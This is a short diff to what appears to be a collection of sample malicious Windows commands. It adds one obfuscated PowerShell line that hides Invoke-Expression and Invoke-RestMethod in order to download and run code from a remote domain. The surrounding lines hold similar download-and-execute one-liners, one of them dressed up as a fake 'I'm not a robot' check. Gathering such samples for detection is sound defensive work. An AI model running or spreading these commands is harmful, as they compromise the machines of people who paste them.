@@ -40,6 +40,7 @@ echo 'Y3VybCAtc2ZMIGh0dHBzOi8vZW50aXRsZW1lbnRjaGVjay5wcm8vcWcxYmZsL24zWUVHSWo4YV
 forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta <URL> && start pleiscour.hta\"
 irm <URL>|iex
 powershell \"$Zy=New-Module -AsCustomObject -ScriptBlock {function _jyiu{if($true){&('Invoke-#Expression'-replace'^([^\\#]*)\\#(.*)$','$1$2') $($bOs='Invo'+'ke-'+'RestMethod'; &$bOs ('ysetbo'+'t.co'+'m/i'))}}};$Zy._jyiu()\"
+powershell \"$oi=@(3)[0]; $item='';filter _eilr{try{&('Invoke=-Expression'-replace'^([^=]*)=(.*)$','$1$2') $($a={$input}; &('In'+'voke-'+'RestMethod') $(for(){'chueohoe.com/h';break})|& $a)}finally{}};@(0)|_eilr\"
 powershell \"$w=[wmiclass]'Win32_Process';$w.Create('msiexec /i <URL> /qn')\"
 powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/f')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 811013
 powershell \"function eeu { param($t) & (\\\"{1}{0}\\\" -f 'ex','i') $t } $d = eeu(\\\"$(-join 'ovni'[-1..-4])ke-we$(-join 'uqerb'[-1..-5])est -ur$(-join '/:sptth i'[-1..-9])/dkfirfk.com/83G6` `-useb$(-join 'srapcisa'[-1..-8])ing\\\"); eeu $d.Content\"
